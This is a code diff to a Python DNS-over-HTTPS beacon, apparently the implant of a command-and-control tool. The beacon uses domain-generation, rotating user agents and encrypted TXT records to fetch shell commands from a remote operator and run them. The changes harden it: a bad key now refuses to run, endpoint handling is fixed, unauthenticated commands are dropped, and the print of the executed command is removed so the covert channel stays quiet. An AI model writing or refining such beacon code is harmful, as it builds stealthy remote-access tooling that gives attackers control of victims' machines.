@@ -21,7 +21,6 @@ from __future__ import annotations
 
 import base64
 import json
-import os
 import random
 import time
 import uuid
@@ -68,7 +67,7 @@ def unwrap_txt(payload: str, wrap_prefix: str = "", wrap_suffix: str = "") -> st
     """
     result = payload
     if wrap_prefix and result.startswith(wrap_prefix):
-        result = result[len(wrap_prefix):]
+        result = result[len(wrap_prefix) :]
     if wrap_suffix and result.endswith(wrap_suffix):
         result = result[: -len(wrap_suffix)]
     return result
@@ -125,7 +124,9 @@ class DoHBeacon:
         self.wrap_prefix = wrap_prefix
         self.wrap_suffix = wrap_suffix
         self.proxy = proxy
-        self.hostname = os.uname().nodename
+        import platform
+
+        self.hostname = platform.node() or "unknown"
         self._fernet = None
         self._dga = None
         if dga_seed:
@@ -137,8 +138,11 @@ class DoHBeacon:
                 from cryptography.fernet import Fernet
 
                 self._fernet = Fernet(encryption_key)
-            except Exception:
-                self._fernet = None
+            except Exception as exc:
+                # Fail closed: a key the operator typed must never
+                # silently degrade the channel to plaintext DNS, which
+                # would also make the TXT command path unauthenticated.
+                raise ValueError(f"invalid DoH Fernet key ({exc}); refusing to run the beacon unencrypted") from exc
 
     @property
     def current_domain(self) -> str:
@@ -196,12 +200,17 @@ class DoHBeacon:
         Returns:
             Parsed JSON response dict, None on any failure.
         """
+        from urllib.parse import urlparse
+
         import requests
 
-        uri = random.choice(self.uri_pool)
         endpoint = self.resolver_url
-        if uri and not endpoint.rstrip("/").endswith(uri):
-            endpoint = f"{endpoint.rstrip('/')}{uri}"
+        if not urlparse(endpoint).path.strip("/"):
+            # Bare-host resolver: the pool carries the JSON API path
+            # (/dns-query for Cloudflare, /resolve for Google). A resolver
+            # that already declares its path is used verbatim — appending
+            # a pool URI to it would build an invalid endpoint.
+            endpoint = f"{endpoint.rstrip('/')}{random.choice(self.uri_pool)}"
         headers = {
             "accept": DOH_JSON_ACCEPT,
             "user-agent": random.choice(self.user_agents),
@@ -289,14 +298,23 @@ class DoHBeacon:
         return sent
 
     def run(self) -> None:
-        """Main beacon loop: check-in -> execute command -> send result -> sleep."""
+        """Main beacon loop: check-in -> execute command -> send result -> sleep.
+
+        Commands only reach the execute path when they carry the
+        operator's encrypted framing (Fernet key): an unauthenticated
+        TXT injection (spoofed resolver response) is never executed.
+        Command text and output stay out of stdout — a covert channel
+        must not announce what it runs.
+        """
         print(f"DoH Beacon {self.beacon_id} starting on {self.hostname}")
         print(f"Domain: {self.current_domain}, Resolver: {self.resolver_url}, Sleep: {self.sleep_seconds}s")
         while True:
             try:
                 command = self.check_in()
                 if command and command.strip():
-                    print(f"Executing: {command}")
+                    if self._fernet is None:
+                        time.sleep(self.sleep_seconds)
+                        continue
                     from core.safe_exec import safe_run_shell
 
                     proc = safe_run_shell(
